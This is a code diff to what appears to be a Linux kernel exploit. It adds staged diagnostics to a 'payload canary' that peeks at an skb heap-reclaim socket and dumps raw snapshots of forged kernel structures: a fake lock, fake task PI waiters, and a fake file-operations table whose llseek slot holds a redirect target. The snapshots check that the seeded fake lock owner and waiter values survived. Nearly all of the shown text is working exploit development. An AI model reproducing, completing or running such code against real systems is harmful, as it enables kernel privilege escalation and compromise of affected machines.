@@ -388,26 +388,50 @@ static void route_spin_userspace(void) {
  *        target into the fake fops' llseek slot.
  * The initial roots are fake_w0 for lock A, fake_w0+0x100 for lock B when
  * dual-lock scanning is enabled, and zero for the fake task's PI tree. */
-static int route_payload_canary(void) {
+static int route_payload_canary(const char *stage) {
   int fd = reclaim_receiver_fd();
   if (fd < 0) {
-    pr_warning("canary: no reclaim socket\n");
+    pr_warning("canary[%s]: no reclaim socket\n",
+               stage ? stage : "unknown");
     return 0;
   }
   size_t total = (size_t)SKB_SEND_SIZE * SKB_RECLAIM_SENDS;
   unsigned char *buf = malloc(total);
   if (!buf) {
-    pr_warning("canary peek allocation failed bytes=%zu\n", total);
+    pr_warning("canary[%s] peek allocation failed bytes=%zu\n",
+               stage ? stage : "unknown", total);
     return 0;
   }
   errno = 0;
   ssize_t n = recv(fd, buf, total, MSG_DONTWAIT | MSG_PEEK);
   int err = errno;
   if (n <= 0) {
-    pr_warning("canary peek ret=%zd errno=%d\n", n, err);
+    pr_warning("canary[%s] peek ret=%zd errno=%d\n",
+               stage ? stage : "unknown", n, err);
     free(buf);
     return 0;
   }
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+  size_t row_capacity = ((size_t)n / ORDER3_SIZE + 1) * 256 + 512;
+  char *rows = malloc(row_capacity);
+  size_t rows_len = 0;
+  if (rows) {
+    int header_len = snprintf(
+        rows, row_capacity,
+        "PAYLOAD-SNAPSHOT-BEGIN stage=%s bytes=%zd requested=%zu "
+        "fake_lock=%016zx fake_w0=%016zx fake_task=%016zx "
+        "expected_lock_owner=%016zx\n",
+        stage ? stage : "unknown", n, total, fake_lock, fake_w0, fake_task,
+        (size_t)(fake_task | 1));
+    if (header_len > 0)
+      rows_len = (size_t)header_len < row_capacity
+                     ? (size_t)header_len : row_capacity;
+  } else {
+    pr_warning("canary[%s] raw snapshot report allocation failed\n",
+               stage ? stage : "unknown");
+  }
+#endif
   int mutated = 0;
   size_t chunks_scanned = 0;
   size_t changed_chunks = 0;
@@ -418,16 +442,47 @@ static int route_payload_canary(void) {
     chunks_scanned++;
     const unsigned char *c = buf + pos;
     uint64_t lock_root = 0, lock_left = 0, pi_root = 0, pi_left = 0;
-    uint64_t owner = 0, llseek = 0, waiter_pc = 0, waiter_right = 0;
+    uint64_t fops_owner = 0, llseek = 0;
+    uint64_t waiter_pc = 0, waiter_right = 0;
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+    uint64_t lock_owner = 0, waiter_lock = 0;
+#endif
     uint64_t lockb_root = 0, lockb_left = 0, waiterb_pc = 0;
     memcpy(&lock_root, c + LOCK_OFF + 0x08, 8);
     memcpy(&lock_left, c + LOCK_OFF + 0x10, 8);
     memcpy(&pi_root, c + FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 8);
     memcpy(&pi_left, c + FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 8);
-    memcpy(&owner, c + FOPS_TABLE_OFF + FOPS_OWNER_OFF, 8);
+    memcpy(&fops_owner, c + FOPS_TABLE_OFF + FOPS_OWNER_OFF, 8);
     memcpy(&llseek, c + FOPS_TABLE_OFF + FOPS_LLSEEK_OFF, 8);
     memcpy(&waiter_pc, c + W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF, 8);
     memcpy(&waiter_right, c + W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, 8);
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+    memcpy(&lock_owner, c + LOCK_OFF + 0x18, 8);
+    memcpy(&waiter_lock, c + W0_OFF + FAKE_WAITER_LOCK_OFF, 8);
+    if (rows && rows_len < row_capacity) {
+      int row_len = snprintf(
+          rows + rows_len, row_capacity - rows_len,
+          "PAYLOAD-SNAPSHOT stage=%s chunk=%zu root=%016llx "
+          "left=%016llx lock_owner=%016llx fops_owner=%016llx "
+          "w0_lock=%016llx "
+          "seed_ok=%d\n",
+          stage ? stage : "unknown", chunks_scanned - 1,
+          (unsigned long long)lock_root, (unsigned long long)lock_left,
+          (unsigned long long)lock_owner, (unsigned long long)fops_owner,
+          (unsigned long long)waiter_lock,
+          lock_root == (uint64_t)fake_w0 &&
+              lock_left == (uint64_t)fake_w0 &&
+              lock_owner == ((uint64_t)fake_task | 1ULL) &&
+              waiter_lock == (uint64_t)fake_lock);
+      if (row_len > 0) {
+        size_t available = row_capacity - rows_len;
+        rows_len += (size_t)row_len < available
+                        ? (size_t)row_len : available;
+      }
+    }
+#endif
     /* Dual-lock scan: lock B's words (LOCK_OFF+0x100 block). */
     memcpy(&lockb_root, c + LOCK_OFF + 0x108, 8);
     memcpy(&lockb_left, c + LOCK_OFF + 0x110, 8);
@@ -452,13 +507,13 @@ static int route_payload_canary(void) {
     mutated = 1;
     changed_chunks++;
     pr_info("canary MUTATED pos=%#zx lock_root=%016llx lock_left=%016llx "
-            "pi_root=%016llx pi_left=%016llx owner=%016llx llseek=%016llx "
+            "pi_root=%016llx pi_left=%016llx fops_owner=%016llx llseek=%016llx "
             "w0_pi_pc=%016llx w0_pi_right=%016llx "
             "lockb_root=%016llx lockb_left=%016llx w0b_pi_pc=%016llx "
             "changed_a=%d changed_b=%d changed_task_pi=%d\n",
             pos, (unsigned long long)lock_root,
             (unsigned long long)lock_left, (unsigned long long)pi_root,
-            (unsigned long long)pi_left, (unsigned long long)owner,
+            (unsigned long long)pi_left, (unsigned long long)fops_owner,
             (unsigned long long)llseek,
             (unsigned long long)waiter_pc,
             (unsigned long long)waiter_right,
@@ -468,20 +523,46 @@ static int route_payload_canary(void) {
             task_pi_changed);
   }
   size_t expected_chunks = total / ORDER3_SIZE;
-  pr_info("canary peek bytes=%zd requested=%zu order3_scanned=%zu/%zu "
+  pr_info("canary[%s] peek bytes=%zd requested=%zu order3_scanned=%zu/%zu "
           "trailing=%zu changed_chunks=%zu lock_a=%zu lock_b=%zu "
           "task_pi=%zu mutated=%d\n",
-          n, total, chunks_scanned, expected_chunks,
+          stage ? stage : "unknown", n, total, chunks_scanned, expected_chunks,
           (size_t)n - chunks_scanned * ORDER3_SIZE, changed_chunks,
           lock_a_changed_chunks, lock_b_changed_chunks,
           task_pi_changed_chunks, mutated);
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+  if (rows) {
+    size_t written = 0;
+    while (written < rows_len) {
+      size_t batch = rows_len - written;
+      if (batch > 4096)
+        batch = 4096;
+      ssize_t result = syscall(SYS_write, 2, rows + written, batch);
+      if (result <= 0)
+        break;
+      written += (size_t)result;
+    }
+    if (written < rows_len)
+      pr_warning("canary[%s] raw snapshot log incomplete bytes=%zu/%zu\n",
+                 stage ? stage : "unknown", written, rows_len);
+    free(rows);
+  }
+#endif
   if ((size_t)n < total) {
-    pr_warning("canary peek incomplete: negative result does not cover "
-               "the full reclaim stream\n");
+    pr_warning("canary[%s] peek incomplete: negative result does not cover "
+               "the full reclaim stream\n", stage ? stage : "unknown");
   }
   free(buf);
   return mutated;
 }
+
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+void route_payload_snapshot(const char *stage) {
+  (void)route_payload_canary(stage);
+}
+#endif
 
 /* The never-ready fd that keeps the blocked select asleep: an empty
  * pipe read-end polls never (POLLIN needs data, POLLPRI never fires),
@@ -922,7 +1003,7 @@ void do_pselect_fake_lock_route(void) {
     pr_info("route walk attempt=%d/%d calls=%d success=%d walk_us=%d\n",
             route_attempt, PSELECT_CFI_ROUTE_ATTEMPTS, calls, success,
             atomic_load(&consumer_walk_us));
-    (void)route_payload_canary();
+    (void)route_payload_canary("after-fops-walk");
 
     int route_signal = calls > 0 && success > 0;
     if (route_signal) {
@@ -1735,6 +1816,10 @@ struct readiness_block_monitor {
   atomic_int sample_ready;
   atomic_int stop;
   atomic_int saw_block;
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+  atomic_int payload_snapshot_done;
+#endif
   int open_errno;
   long sched_ret;
   int sched_errno;
@@ -2896,6 +2981,17 @@ static void *readiness_block_monitor_thread(void *arg) {
       rmg_diag_checkpoint("readiness-monitor-blocked", monitor->tid, polls);
 #endif
 #if defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+      if (!atomic_exchange_explicit(&monitor->payload_snapshot_done, 1,
+                                    memory_order_acq_rel)) {
+        rmg_diag_checkpoint("payload-snapshot-waitpoint",
+                            monitor->tid, polls);
+        route_payload_snapshot("pselect-blocked-no-sched");
+        rmg_diag_checkpoint("payload-snapshot-waitpoint-done",
+                            monitor->tid, polls);
+      }
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
       rmg_diag_checkpoint("readiness-monitor-sched-skipped", monitor->tid,
                           polls);
@@ -3253,6 +3349,10 @@ void do_readiness_pause_route(void) {
     atomic_init(&monitor.sample_ready, 0);
     atomic_init(&monitor.stop, 0);
     atomic_init(&monitor.saw_block, 0);
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+    atomic_init(&monitor.payload_snapshot_done, 0);
+#endif
 #if defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY
     atomic_init(&monitor.locker_tid, 0);
     atomic_init(&monitor.locker_stat_ready, 0);
@@ -3765,9 +3865,9 @@ void do_readiness_pause_route(void) {
             route_attempt, PSELECT_CFI_ROUTE_ATTEMPTS, calls, success,
             atomic_load(&consumer_walk_us));
 #if defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && RMG_DIAG_UCLAMP_TRIGGER_ONLY
-    int canary_mutated = route_payload_canary();
+    int canary_mutated = route_payload_canary("after-pselect");
 #else
-    (void)route_payload_canary();
+    (void)route_payload_canary("after-pselect");
 #endif
 
     int route_signal = atomic_load(&monitor.saw_block) && overlay_ok &&
